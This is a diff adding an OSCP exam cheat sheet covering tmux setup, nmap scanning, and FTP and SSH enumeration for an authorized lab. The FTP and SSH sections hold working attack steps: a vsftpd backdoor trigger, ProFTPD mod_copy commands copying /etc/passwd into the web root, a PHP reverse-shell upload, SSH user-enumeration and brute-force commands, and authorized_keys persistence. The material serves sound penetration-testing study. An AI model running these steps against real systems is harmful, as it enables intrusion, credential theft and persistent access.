@@ -1,0 +1,2108 @@
+<blockquote><p><strong>PRE-EXAM ONLY — external links:</strong> the few external links in this file (tmux install sources) are pre-exam research/setup only. Do not fetch or install anything during the exam; everything exam-day is offline in this app.</p></blockquote>
+<details id="ref-0-table-of-contents" open>
+<summary>📋 Contents — Enumeration</summary>
+<p><a href="#ref-0-v5-navigation-note">0. Start here — one machine at a time</a> · <a href="#ref-1-pre-engagement-setup">1. Pre-engagement setup</a> (tmux config lives in <a href="#ref-appendix-a-tmux">Appendix A</a>) · <a href="#ref-2-reconnaissance-host-discovery">2. Host discovery</a> · <a href="#ref-3-nmap-port-scanning">3. Nmap &amp; port scanning</a> · <a href="#ref-4-service-enumeration-every-port">4. Service enumeration — every port</a> · <a href="#ref-5-vulnerability-identification">5. Vulnerability identification</a> · <a href="#ref-appendix-a-tmux">Appendix A — tmux setup &amp; operator runbook</a></p>
+</details>
+<h2 id="ref-0-v5-navigation-note">0. START HERE — one machine at a time</h2>
+<div class="refExamQuickstart">
+<h3>Multi-machine workflow (one target at a time)</h3>
+<p><strong>One target = one tmux session + one folder.</strong> Never use a persistent/global <code>export IP</code> for the entire OSCP exam. Use <code>~/bin/target.sh</code> (installed and tested before the exam) to set per-session variables.</p>
+<p><strong>Launch syntax:</strong> run the script directly from your normal shell, <code>~/bin/target.sh 192.168.132.169</code> (or <code>target.sh 192.168.132.169</code> if <code>~/bin</code> is on <code>PATH</code>). <strong>Do not prefix it with <code>tmux</code>.</strong> The script itself creates the per-target tmux session and attaches/switches to it. Running <code>tmux target.sh 192.168.132.169</code> asks tmux to execute a tmux command named <code>target.sh</code>; it does not launch the shell script and can produce <code>no server running on /tmp/tmux-UID/default</code> when no server exists.</p>
+<pre class="ref-code"><code class="language-bash"># Run ONE command, then detach (Ctrl+A, d) or use another terminal
+~/bin/target.sh 10.10.10.5 --lport 4444
+~/bin/target.sh 10.10.10.6 --lport 4445
+
+# Active Directory: separate sessions for each in-scope host
+~/bin/target.sh DC01 --ip 10.10.10.100 --domain corp.local --dc 10.10.10.100 --lport 4446
+~/bin/target.sh WS01 --ip 10.10.10.101 --domain corp.local --dc 10.10.10.100 --lport 4447
+~/bin/target.sh WS02 --ip 10.10.10.102 --domain corp.local --dc 10.10.10.100 --lport 4448
+
+# Optional NOTES session, NOT a machine to scan:
+~/bin/target.sh AD_set --domain corp.local --dc 10.10.10.100
+
+# In the target pane: check before EVERY scan or listener
+printf 'TARGET=%s IP=%s LHOST=%s LPORT=%s DOMAIN=%s DC=%s\n' \
+ "$TARGET" "$IP" "$LHOST" "$LPORT" "$DOMAIN" "$DC"
+pwd
+test -n "$IP" &amp;&amp; mkdir -p scans/nmap &amp;&amp; sudo nmap -Pn -n -p- --open -oA scans/nmap/tcp-all "$IP"</code></pre>
+<p><strong>Why:</strong> working files stay under <code>~/oscp/&lt;target&gt;/</code>; <code>LHOST</code> comes from your local <code>tun0</code> when the session starts, and simultaneous listeners need unique <code>LPORT</code>s. The <code>AD_set</code> session deliberately has no <code>IP</code>. Use the real assigned IPs, not the examples above.</p>
+<p><strong>Session switching:</strong> <kbd>Ctrl+A</kbd>, then <kbd>s</kbd> (tmux session picker). Re-running <code>target.sh</code> for an existing session <em>reattaches</em> without replacing its variables. <code>tmux set-environment</code> affects <em>future</em> processes, not open shells; avoid changing target IPs in place.</p>
+<div class="quickLinks"><a href="#ref-1-3-tmux-setup-never-work-without-it">Pre-exam: install scripts</a><a href="#ref-exam-tmux-operator-runbook">During exam: tmux + logs</a><a href="#ref-3-1-nmap-workflow-fast-default-adaptive-rate">Nmap workflow</a><a href="#ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">HTTP / Nikto</a></div>
+</div>
+<h2 id="ref-1-pre-engagement-setup">1. PRE-ENGAGEMENT SETUP</h2>
+<details id="ref-1-1-environment-variables">
+<summary>⚙️ 1.1 Target variables — no global IP</summary>
+<p><b>Multiple OSCP machines:</b> do <b>not</b> put <code>export IP=10.10.10.x</code> into <code>~/.bashrc</code>, <code>~/.zshrc</code> or a shared terminal. Every machine must have its own IP, evidence and scan path. The <a href="#ref-1-3-tmux-setup-never-work-without-it">tmux target.sh setup</a> defines environment variables separately per session; the <a href="#ref-exam-tmux-operator-runbook">During Exam runbook</a> shows launching several sessions.</p>
+<pre class="ref-code"><code class="language-bash"># Verify BEFORE exam day: commands and display interfaces
+command -v tmux nmap awk sed
+tmux -V  # target.sh requires tmux with 'new-session -e' support
+ip -4 -o addr show dev tun0  # run again after connecting the exam VPN
+# No persistent/exported IP or DOMAIN/DC at global shell startup.</code></pre>
+<p><b>During the exam:</b> <code>IP</code> = that machine only; <code>TARGET</code> = machine label; <code>DOMAIN</code> and <code>DC</code> are optional AD context; <code>LHOST</code> is captured from <code>tun0</code> at session creation; <code>LPORT</code> is optional and should be different when running simultaneous listeners.</p>
+</details>
+<details id="ref-1-2-directory-structure">
+<summary>📁 1.2 Per-machine directory layout (no shared scan output)</summary>
+<p><code>~/bin/target.sh</code> creates a separate folder under <code>~/oscp/</code> for each host. Do not manually run one shared <code>newbox</code> or keep changing a global <code>$IP</code>.</p>
+<pre class="ref-code"><code class="language-text">~/oscp/
+├── 10.10.10.5/            # target A: session oscp_10_10_10_5
+│   ├── loot/
+│   ├── exploits/
+│   └── scans/nmap/         # created by Nmap workflow, NOT tmux setup
+├── 10.10.10.6/            # target B: different session + scan files
+│   ├── loot/
+│   ├── exploits/
+│   └── scans/nmap/         # created by Nmap workflow, NOT tmux setup
+└── AD_set/                # optional separate AD notes/coordination session
+    ├── loot/
+    └── exploits/</code></pre>
+<p>Run Nmap from <b>inside the correct target session</b>. Section 3.1 creates <code>scans/nmap</code> in that session's current directory; the <code>-oA</code> base name is local to that machine. Never scan machine B from machine A's session without explicitly changing the output path.</p>
+</details>
+<p><strong>1.3 tmux setup — moved to <a href="#ref-appendix-a-tmux">Appendix A (tmux setup &amp; operator runbook)</a> at the end of this file.</strong> Install and test <em>before exam day</em> (<code>bash tmux/install.sh</code>, then <code>bash tmux/install.sh --check</code>); do not install or rewrite tmux config during the exam. The full Night Ops theme, clipboard setup, script sources and troubleshooting live in the appendix — nothing was deleted.</p>
+<details id="ref-1-4-wordlists-every-important-path">
+<summary>📚 1.4 Wordlists --- Every Important Path</summary>
+<pre class="ref-code"><code class="language-bash"># Passwords
+/usr/share/wordlists/rockyou.txt   # may be rockyou.txt.gz — decompress first: sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz
+/usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt
+/usr/share/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+
+# Web content discovery
+/usr/share/seclists/Discovery/Web-Content/common.txt
+/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+/usr/share/seclists/Discovery/Web-Content/directory-list-2.3-big.txt
+/usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt
+/usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt  # Parameter fuzzing
+
+# DNS
+/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+/usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt
+
+# Usernames
+/usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+/usr/share/seclists/Usernames/Names/names.txt
+
+# SNMP
+/usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt
+
+# Default-credential shortlist source — policy/rate-limit review first; prefer one justified pair on one host.
+/usr/share/seclists/Passwords/Default-Credentials/default-passwords.csv
+</code></pre>
+</details>
+<details id="ref-1-5-tool-verification-confirm-these-are-installed">
+<summary>🛠️ 1.5 Tool Verification --- Confirm These Are Installed</summary>
+<pre class="ref-code"><code class="language-bash"># Core commands — verify BEFORE exam day:
+command -v nmap autorecon gobuster feroxbuster ffuf nikto whatweb wpscan
+command -v hydra hashcat john nxc netexec impacket-psexec evil-winrm
+command -v bloodhound-ce-python rusthound-ce bloodhound-start sharphound responder   # responder: verify installed only — poisoning/spoofing prohibited; passive -A only (see 03 §8.2)
+command -v chisel socat msfconsole searchsploit smbclient ldapsearch snmpwalk
+command -v certipy burpsuite
+command -v git git-dumper
+command -v impacket-dacledit impacket-owneredit impacket-GetLAPSPassword impacket-GetADComputers
+# Optional — only if you use them (NOT stock Kali; absence is not exam-blocking):
+#   pipx install bloodyAD        # only if you actually use bloodyAD
+#   impacket-badsuccessor is not a standard Kali/Impacket binary name — do not chase it;
+#   use the BadSuccessor steps in the AD file instead.
+
+# Versions / local help:
+nxc --version 2&gt;/dev/null
+certipy -v 2&gt;/dev/null
+impacket-psexec -h 2&gt;/dev/null | head
+bloodhound-ce-python -h 2&gt;/dev/null | head
+rusthound-ce -h 2&gt;/dev/null | head
+
+# EXAM RULE REMINDERS:
+# - Burp Community/Free is an allowed example; Burp Pro/commercial offensive services are prohibited.
+# - SQLmap: PROHIBITED on OSCP+; no SQLmap workflow is included here.
+# - Responder poisoning/spoofing: PROHIBITED action.
+# - Metasploit restricted functionality: ONE selected target.
+
+# Prefer Kali packages over surprise pip upgrades immediately before the exam:
+# sudo apt install netexec python3-impacket bloodhound bloodhound-ce-python certipy-ad
+</code></pre>
+</details>
+<details id="ref-1-6-pre-exam-checklist">
+<summary>🔥 1.6 Pre-Exam Checklist</summary>
+<pre class="ref-code"><code>[ ] VPN connected — verify with: ping -c1 &lt;first-target-IP-from-the-control-panel&gt; (from inside that target's session — $IP is empty outside it)
+[ ] tun0 interface up — ip a show tun0
+[ ] Burp Suite running, proxy configured
+[ ] /etc/hosts ready to add entries
+[ ] Note-taking app open (Obsidian/CherryTree)
+[ ] tmux per-pane logging verified (check log contents, not just filenames)
+[ ] Exam control panel open
+[ ] Screenshots folder ready
+[ ] Known good shells: nc listener test, msfvenom test payload
+[ ] Clock started — note exam end time
+[ ] ProtonVPN/any other VPN DISCONNECTED (use only exam VPN)
+[ ] Phone/tablet/other electronic devices removed or put away; no extra unshared monitor/TV
+[ ] Water, snacks ready
+</code></pre>
+</details>
+<hr/>
+<hr/>
+<p><strong>During-exam tmux operator runbook — moved to <a href="#ref-appendix-a-tmux">Appendix A (tmux setup &amp; operator runbook)</a> at the end of this file.</strong> Use the already-tested <code>target.sh</code> and tmux bindings; do not reinstall tmux/plugins or rewrite scripts during the exam. Nothing was deleted.</p>
+<h2 id="ref-2-reconnaissance-host-discovery">2. RECONNAISSANCE &amp; HOST DISCOVERY</h2>
+<details id="ref-2-1-network-sweep-find-live-hosts">
+<summary>🌐 2.1 Network Sweep --- Find Live Hosts</summary>
+<pre class="ref-code"><code class="language-bash"># Define the scope once, from the Exam Control Panel (exact in-scope CIDR only):
+SCOPE_CIDR=10.10.10.0/24   # replace with your exam range — never sweep a hardcoded example range
+
+# Ping sweep
+nmap -sn "$SCOPE_CIDR" -oN scans/nmap/hosts.txt
+
+# ARP discovery does NOT cross tun0 (a layer-3 VPN tunnel has no ARP) — do not use
+# netdiscover / arp-scan here: they return nothing, or your own LAN's hosts.
+# Host discovery on the exam VPN is nmap -sn and fping only (above).
+
+# fping
+fping -a -g "$SCOPE_CIDR" 2&gt;/dev/null
+
+# Range discovery only when the Exam Control Panel scope/routing explicitly justifies it.
+# Start conservatively; validate interesting results with Nmap.
+masscan -p0-65535 $SCOPE_CIDR --rate=1000 -oX scans/nmap/masscan.xml   # $SCOPE_CIDR defined at the top of §2.1
+grep -o 'portid="[0-9]*"' scans/nmap/masscan.xml | grep -o '[0-9]*' | sort -un | paste -sd, -   # parse to a §3.1-style $ports list — masscan output is not a trusted port list unparsed
+# masscan output must be re-parsed — it is not a trusted port list on its own.
+</code></pre>
+</details>
+<details id="ref-2-2-etc-hosts-management">
+<summary>📝 2.2 /etc/hosts Management</summary>
+<pre class="ref-code"><code class="language-bash"># Add target to hosts
+grep -q "$IP" /etc/hosts || echo "$IP domain.local dc01.domain.local" | sudo tee -a /etc/hosts   # /etc/hosts needs root; the guard stops duplicate lines on re-runs
+
+# Tip: Always check if web app needs hostname vs IP
+# Some apps only respond to hostname (virtual hosting)
+curl -H "Host: $DOMAIN" http://$IP/   # $DOMAIN from the cert/banner (§4.5) — never fuzz a hardcoded domain.local
+
+# Vhost discovery
+gobuster vhost -u http://$IP -d "$DOMAIN" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
+ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://$IP -H "Host: FUZZ.$DOMAIN" -fs 0
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-3-nmap-port-scanning">3. NMAP &amp; PORT SCANNING</h2>
+<details id="ref-3-1-nmap-workflow-fast-default-adaptive-rate">
+<summary>🔍 3.1 Nmap Workflow — Reliable Two-Pass Baseline</summary>
+<p><code>[SCAN:RELIABLE] [OUTPUT:TRIAGE]</code></p>
+<blockquote>
+<p><strong>Exam default:</strong> discover open ports first, then fingerprint only those ports. If the port map looks suspiciously sparse, stop noisy enumeration against that host and repeat a clean discovery pass before assuming the service is absent.</p>
+</blockquote>
+<pre class="ref-code"><code class="language-bash"># STEP 0: Create output directory once
+mkdir -p scans/nmap
+
+# STEP 1: CLEAN FULL-TCP DISCOVERY — no -sC/-sV yet
+sudo nmap -Pn -n -p- --open -T4 --max-retries 2 -oA scans/nmap/tcp-all "$IP"
+
+ports=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' scans/nmap/tcp-all.nmap | paste -sd, -)
+echo "Open TCP: $ports"
+
+# STEP 1B: SANITY RECOVERY — only if results look sparse/inconsistent
+# Stop ferox/gobuster/other noisy work against THIS SAME host while validating.
+# sudo nmap -Pn -n -p- --open -T3 --max-retries 3 -oA scans/nmap/tcp-verify "$IP"
+# verify_ports=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' scans/nmap/tcp-verify.nmap | paste -sd, -)
+# echo "Verify TCP: $verify_ports"
+# ports="$verify_ports"   # Uncomment to actually USE the validated list in STEP 2 — otherwise STEP 2 still fingerprints the original suspect list
+# If lists differ materially: inspect --reason, packet loss, VPN/pivot path and one known service.
+
+# STEP 2: TARGETED VERSION + DEFAULT-SCRIPT FINGERPRINT (-sC -sV) — confirmed opens only
+# Standard detail pass for this app (same as 09 §20.2): -sC = default NSE scripts, -sV = version detection.
+test -z "$ports" &amp;&amp; echo "NO OPEN PORTS EXTRACTED — re-check scans/nmap/tcp-all.nmap; do NOT run STEP 2 until $ports is non-empty"   # never "exit 1" here: pasted into an interactive pane it kills your shell
+test -n "$ports" &amp;&amp; sudo nmap -Pn -n -sC -sV -p "$ports" -oA scans/nmap/tcp-detail "$IP"
+
+# OPTIONAL ACCELERATION — only after the path behaves consistently
+# sudo nmap -Pn -n -p- --open --min-rate 1000 --max-retries 2 -oA scans/nmap/tcp-fast "$IP"
+
+# STEP 3: TARGETED UDP FIRST (default) — the high-value UDP ports; fast and evidence-led
+sudo nmap -Pn -n -sU --open -p 53,69,111,123,137,161,500,1194 --max-retries 2 -oA scans/nmap/udp-targeted "$IP"
+# --open filters the noise; remaining open|filtered rows need a service-specific probe, not a version scan.
+# 53 DNS, 69 TFTP, 111 RPC, 123 NTP, 137 NetBIOS, 161 SNMP, 500 ISAKMP, 1194 OpenVPN.
+# Other UDP worth a look only with a reason: 138,162,514 (syslog).
+# TIME-BOXED top-100 UDP (optional, slow): UDP top-100 can take 30+ minutes — run it
+# in the background / on one host at a time and only when the targeted pass justifies it:
+# sudo nmap -Pn -n -sU --top-ports 100 --max-retries 2 -oA scans/nmap/udp-top100 "$IP"
+
+# STEP 4: DEFAULT NSE on confirmed open TCP ports — already covered by -sC in STEP 2;
+# run separately only if STEP 2 was skipped or you need a fresh NSE-only pass.
+# -sC = --script=default. Review the default scripts before the exam:
+# nmap --script-help default
+# Some default scripts are intrusive: run only on authorized in-scope hosts.
+# test -n "$ports" &amp;&amp; sudo nmap -Pn -n --script=default -p "$ports" -oA scans/nmap/nse-default "$IP"   # ONLY if STEP 2 was skipped — STEP 2 (-sC) already ran --script=default
+
+# OPTIONAL: targeted scripts if service evidence justifies them.
+# First run: nmap --script-help smb-enum-shares
+# Then: sudo nmap -Pn -n -p 445 --script smb-enum-shares -oA scans/nmap/nse-smb-shares "$IP"
+
+# STEP 5: OS detection only if it changes the next decision
+# OS detection needs at least one open AND one closed port; with -Pn and an open-only
+# port list it often errors ("requires at least one open and one closed port").
+# Run only if discovery found ≥1 open port AND you have a known-closed port to reference; otherwise skip OS detection — $ports alone does not prove a closed port exists. Treat --osscan-guess output as a hint, not a fact.
+test -n "$ports" &amp;&amp; sudo nmap -Pn -n -O --osscan-guess -oA scans/nmap/os "$IP"
+</code></pre>
+<p><strong>HTTP(S) detected?</strong> Open <a href="#ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">4.5 HTTP / HTTPS</a>: confirm each web URL (scheme, port and hostname), run <strong>Nikto</strong>, then follow up with content discovery and manual verification. Do not launch Nikto against non-web ports.</p>
+<h3>Scan sanity ladder</h3>
+<pre class="ref-code"><code class="language-text">PORT MAP LOOKS WRONG?
+  ↓
+Stop concurrent noisy enumeration against THIS host
+  ↓
+Prove route/VPN/pivot + one known service
+  ↓
+Repeat clean -p- discovery at a calmer timing
+  ↓
+Fingerprint ONLY confirmed opens
+  ↓
+Through SOCKS? use TCP connect (-sT) and smaller known port sets
+  ↓
+Still inconsistent? record it as a network/pivot problem, not "no service"
+</code></pre>
+<p>This is a reliability tactic, not a claim that one timing profile is universally best. Your current VPN/pivot and observed packet loss decide the rate.</p>
+</details>
+<details id="ref-3-2-nmap-tips-tricks">
+<summary>⚡ 3.2 Nmap Tips &amp; Tricks</summary>
+<pre class="ref-code"><code class="language-bash"># Optional acceleration AFTER a stable discovery baseline
+--min-rate 1000 --max-retries 2
+# If results look incomplete, remove the rate floor and retry calmer.
+
+# If firewall dropping packets — use these
+sudo nmap -sS -p"$ports" $IP              # SYN scan (needs root)
+sudo nmap -sA -p"$ports" $IP              # ACK scan (firewall rules)
+sudo nmap -sN -p"$ports" $IP              # NULL scan — Unix only, skip on Windows
+sudo nmap -sF -p"$ports" $IP              # FIN scan — Unix only, skip on Windows
+# -sN/-sF only distinguish open/filtered on Unix-like stacks; skip them on Windows targets (Windows RSTs every probe).
+
+# If host appears "down" but you know it's up
+nmap -Pn $IP                       # Skip host discovery
+nmap -Pn --disable-arp-ping $IP
+
+# Scan through proxychains (for pivoting)
+proxychains nmap -sT -Pn -p 80,443,445,22,3389 192.168.x.x
+
+# Output all formats at once
+nmap -sC -sV -p"$ports" $IP -oA scans/nmap/tcp-detail   # reuses the §3.1 STEP 2 filename — do not confuse it with tcp-all (STEP 1 discovery)
+
+# Extract just open port numbers from result
+awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' scans/nmap/tcp-detail.nmap   # same awk as §3.1 — grep "open" also matches open|filtered and banner text
+
+# Parse nmap XML with python (automation)
+python3 -c "
+import xml.etree.ElementTree as ET
+tree = ET.parse('scans/nmap/tcp-detail.xml')
+for port in tree.findall('.//port[@protocol=\"tcp\"]'):
+    state = port.find('state').get('state')
+    if state == 'open':
+        print(port.get('portid'), port.find('service').get('name',''), port.find('service').get('product',''))
+"
+</code></pre>
+</details>
+<details id="ref-3-3-autorecon-background-assistant-manual-enumeration-still-primary">
+<summary>🚀 3.3 AutoRecon — Background Assistant, Manual Enumeration Still Primary</summary>
+<pre class="ref-code"><code class="language-bash"># Basic
+# TRADE-OFF: AutoRecon runs its own full-TCP + top-UDP + per-service scans — it DUPLICATES
+# the §3.1 manual pass. Run it INSTEAD OF the manual full-TCP pass on low-priority hosts,
+# or only after the manual pass; when outputs disagree, §3.1's tcp-all.nmap is authoritative.
+sudo autorecon $IP
+
+# Multiple targets
+sudo autorecon 10.10.10.1 10.10.10.2 10.10.10.3
+
+# With options
+sudo autorecon $IP --single-target --output ~/oscp/$IP/   # AutoRecon creates results/$IP/ inside it — §1.2's scans/ layout is for the manual §3.1 pass
+
+# Autorecon output structure:
+# results/$IP/
+# ├── scans/
+# │   ├── _quick_tcp_nmap.txt
+# │   ├── _full_tcp_nmap.txt
+# │   ├── _top_20_udp_nmap.txt
+# │   ├── tcp80/            ← web enum if port 80 found
+# │   ├── tcp445/           ← smb enum if port 445 found
+# │   └── ...
+# └── report/
+
+# TIP: While AutoRecon runs, manually enumerate the highest-signal services.
+# Do NOT let automated output become a substitute for reading Nmap/service output.
+# Recent 2026 exam feedback repeatedly mentions missed clues sitting directly in tool output.
+# Work in parallel, but maintain one concise findings table per target.
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-4-service-enumeration-every-port">4. SERVICE ENUMERATION --- EVERY PORT</h2>
+<details id="ref-4-1-ftp-port-21">
+<summary>📁 4.1 FTP --- Port 21</summary>
+<p><code>[PORT:21] [SERVICE:FTP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+banner=$(nc -nv $IP 21 2&gt;&amp;1 | head -1)
+echo $banner                     # Note version!
+searchsploit $(echo $banner | awk '{print $1,$2}')
+
+# ── ANONYMOUS LOGIN ──
+mkdir -p loot/ftp
+ftp $IP
+# user: anonymous  pass: (blank) or anonymous@domain.com or press Enter
+ftp&gt; binary              # Binary mode FIRST, before any ls/get/put — a text-mode transfer corrupts binaries silently
+ftp&gt; ls -la              # Show hidden files
+ftp&gt; pwd                 # Confirm the remote working directory
+ftp&gt; passive             # Toggle passive/active mode if LIST or data transfers hang/fail
+ftp&gt; ls -la              # Retry the listing after changing the mode
+ftp&gt; get NECESSARY_FILE loot/ftp/TARGET-NECESSARY_FILE  # Retrieve only the exact justified artifact; choose a unique local name
+ftp&gt; put shell.php       # Upload only if writable and justified by the attack path
+# If LIST fails but login works: toggle passive mode, retry LIST, then inspect client status.
+# If a transfer is corrupt: confirm binary mode and retry to a unique local destination.
+# Do not use mget/mirror by default; list first and retrieve only what is necessary.
+
+# ── FTP UPLOAD → WEB-EXECUTED PHP (CHECK THIS PATH) ──
+# If the FTP directory is inside / mapped to a web-accessible directory:
+# 1) Confirm the matching web URL/path (e.g. FTP uploads land in the web root).
+# 2) Verify PHP is enabled for that directory; an uploaded .php file alone
+#    does not prove it will execute.
+# 3) In an authorized lab, upload a PHP reverse shell configured with your
+#    Kali tun0 IP ($LHOST) and listener port ($LPORT, e.g. 4444):
+#       ftp> put php-reverse-shell.php
+# 4) On Kali: nc -lvnp $LPORT   # same port as step 3
+# 5) Browse to http://$IP/<web-path>/php-reverse-shell.php to trigger it.
+# If it does not connect, re-check URL-to-filesystem mapping, PHP handling,
+# upload permissions, callback IP/port and network reachability.
+
+# ── QUICK MANUAL DEFAULT-CREDENTIAL CHECK ──
+# Also try admin:admin manually when anonymous access is unavailable.
+# At the FTP prompt: Name: admin  |  Password: admin
+# Example: ftp $IP  →  admin  →  admin
+
+# ── LIST FIRST; DO NOT BULK-MIRROR THE SHARE ──
+# Current OSCP+ guidance forbids downloading exam files/source locally unless
+# necessary to compromise the machine. Enumerate names first, then retrieve only
+# the exact justified artifact and delete the local copy after the objective.
+curl --user 'anonymous:' --list-only "ftp://$IP/"
+# Example only when necessary:
+# curl --user 'anonymous:' "ftp://$IP/path/NECESSARY_FILE" -o loot/NECESSARY_FILE
+
+# ── ONLINE GUESSING — LAST RESORT ──
+# Confirm scope + lockout policy; use only a small, evidence-derived shortlist.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -L users.txt -P "$SHORTLIST" $IP ftp -t 2 -V
+test -s "$SHORTLIST" &amp;&amp; medusa -h $IP -U users.txt -P "$SHORTLIST" -M ftp -t 2
+
+# ── NMAP SCRIPTS ──
+nmap -Pn -n --script ftp-anon,ftp-syst -p21 $IP
+
+# ── KNOWN VULNERABILITIES ──
+# vsftpd 2.3.4 → BACKDOOR → connects on port 6200 after :) in username
+nmap --script ftp-vsftpd-backdoor $IP
+# Manual trigger:
+echo -e "USER user:)\nPASS pass" | nc $IP 21
+nc -w 5 $IP 6200   # 5s timeout — if no prompt, the backdoor did not trigger; move on
+
+# ProFTPd mod_copy → unauthenticated file copy (CVE-2015-3306)
+# ProFTPD 1.3.5, mod_copy; fixed 1.3.5a / 1.3.6rc1; published 18 May 2015; CVSS 10.0; CISA KEV 8 Oct 2026.
+# Validate: SITE CPFR/CPTO must work BEFORE login — if the server demands login first, mod_copy is not exposed this way.
+nc $IP 21
+SITE CPFR /etc/passwd
+SITE CPTO /var/www/html/passwd.txt
+# Then curl http://$IP/passwd.txt
+
+# ── TIPS ──
+# Always check:
+#   - config files (.conf, .ini, .cfg)
+#   - .bash_history
+#   - backup files (.bak, .old, .zip)
+#   - Database dumps (.sql)
+#   - SSH keys (id_rsa, authorized_keys)
+</code></pre>
+</details>
+<details id="ref-4-2-ssh-port-22">
+<summary>🔐 4.2 SSH --- Port 22</summary>
+<p><code>[PORT:22] [SERVICE:SSH]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+ssh -V   # local CLIENT version, not the target's — lead with the banner / nmap -sV below
+nc -nv $IP 22 2&gt;&amp;1 | head -1     # Banner = version
+nmap -sV -p22 $IP                 # Also shows version
+
+# ── ALGORITHM ENUMERATION ──
+nmap --script ssh2-enum-algos -p22 $IP
+ssh -o "KexAlgorithms=+diffie-hellman-group1-sha1" user@$IP  # Old algos
+# If "no matching key exchange" error:
+ssh -oKexAlgorithms=+diffie-hellman-group14-sha1 user@$IP
+# If the failure is "no matching host key type found" (old ssh-rsa host key), fix the HOST KEY layer, not KEX:
+ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa user@$IP   # only after the banner proves an old OpenSSH
+
+# ── USER ENUMERATION (CVE-2018-15473) ──
+# Copy the PoC to your working dir first (do not run it from the read-only Exploit-DB tree):
+searchsploit -m 45233   # copies 45233.py here; check it exists with: ls 45233.py
+python3 ./45233.py $IP 22 root   # CVE-2018-15473 — OpenSSH &lt; 7.7 only; disclosed 15 Aug 2018, CVSS 5.3, fixed 7.7
+# Or:
+# MSF ONE-TARGET LOCK — only after choosing this target: use auxiliary/scanner/ssh/ssh_enumusers
+
+# ── PRIVATE KEY USAGE ──
+chmod 600 id_rsa
+ssh -i id_rsa user@$IP
+ssh -i id_rsa user@$IP -p 2222   # Custom port
+
+# ── TMUX / TERMINAL COMPATIBILITY ──
+# If SSH works outside tmux but fails inside with "Terminal initialization failure":
+# Force a compatible terminal type and allocate a TTY:
+TERM=xterm-256color ssh -tt -i id_rsa user@$IP
+# For a custom port:
+TERM=xterm-256color ssh -tt -i id_rsa -p 2222 user@$IP
+# A post-quantum key-exchange warning is separate; it does not cause this terminal error.
+# If passphrase protected:
+ssh2john id_rsa &gt; id_rsa.hash
+john id_rsa.hash --wordlist=rockyou.txt
+hashcat -m 22921 id_rsa.hash rockyou.txt
+
+# ── ONLINE GUESSING — LAST RESORT ──
+# Confirm scope + lockout policy; use only a small, evidence-derived shortlist.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -l root -P "$SHORTLIST" $IP ssh -t 2 -f
+test -s "$SHORTLIST" &amp;&amp; hydra -L users.txt -P "$SHORTLIST" $IP ssh -t 2 -f
+
+# ── COMMON DEFAULT CREDS ──
+# root:root | admin:admin | vagrant:vagrant   # pi:raspberry is Raspberry Pi only, not a generic SSH default
+# ubuntu:ubuntu | user:user | guest:guest
+
+# ── USEFUL FLAGS ──
+ssh -o StrictHostKeyChecking=no user@$IP            # Skip host check
+ssh -o UserKnownHostsFile=/dev/null user@$IP        # Don't save to known_hosts
+ssh user@$IP -L 8080:localhost:80                   # Local port forward
+ssh user@$IP -D 1080                                # SOCKS proxy
+ssh user@$IP -N -f -L 8080:127.0.0.1:80            # Background tunnel
+
+# ── WRITE AUTHORIZED_KEYS (if .ssh dir writable) ──
+ssh-keygen -t rsa -b 4096 -f /tmp/oscp_key -N ""
+cat /tmp/oscp_key.pub     # Copy this
+# On target:
+echo "PUBKEY" &gt;&gt; /home/user/.ssh/authorized_keys
+chmod 600 /home/user/.ssh/authorized_keys
+# Connect:
+ssh -i /tmp/oscp_key user@$IP
+
+# ── CVEs ──
+# OpenSSH &lt; 7.7 → User enumeration (CVE-2018-15473 — see the 45233.py block above; do not re-list here)
+# regreSSHion CVE-2024-6387 — remote unauth RCE, OpenSSH 8.5p1–9.8p1, CVSS 8.1, 1 Jul 2024 — full card below in this section (LAST RESORT race; do not burn privesc time on it)
+# OpenSSH 7.2p1 → Xauth injection
+searchsploit openssh 7.2
+</code></pre>
+
+<h3>CVE-2024-6387 — regreSSHion</h3>
+<p><span class="v16-ref-tier v16-ref-last">! LAST RESORT</span> <strong>ACCESS: REMOTE unauthenticated · RESULT: potential root RCE · RELIABILITY: race/complex</strong>. Disclosed 1 Jul 2024 · CVSS 8.1. Qualys identified vulnerable upstream OpenSSH ranges including 8.5p1 up to but not including 9.8p1 on glibc-based Linux, subject to distro fixes/backports. Treat this as a triage candidate, not a first-line OSCP exploit.</p>
+<p><b>REMOTE, not Linux LPE — do not burn privesc time on it.</b> This belongs to enumeration/foothold (remote OpenSSH RCE, race in glibc), not to the Linux privilege-escalation sequence. The <code>nmap</code> check below runs from Kali, not from the target.</p>
+<pre class="ref-code"><code class="language-bash">ssh -V  # Kali: prints YOUR client version — never use as target-server evidence; use nmap -sV -p22 / banner grab for the server
+# $TARGET = the SSH host under test (target IP from the enumeration notes):
+export TARGET='<target-ip>'
+nmap -sV -p22 "$TARGET"
+# Then verify the exact distro package revision / vendor patch status.
+# Do NOT burn exam time on a race exploit while simpler evidence-backed paths remain.</code></pre>
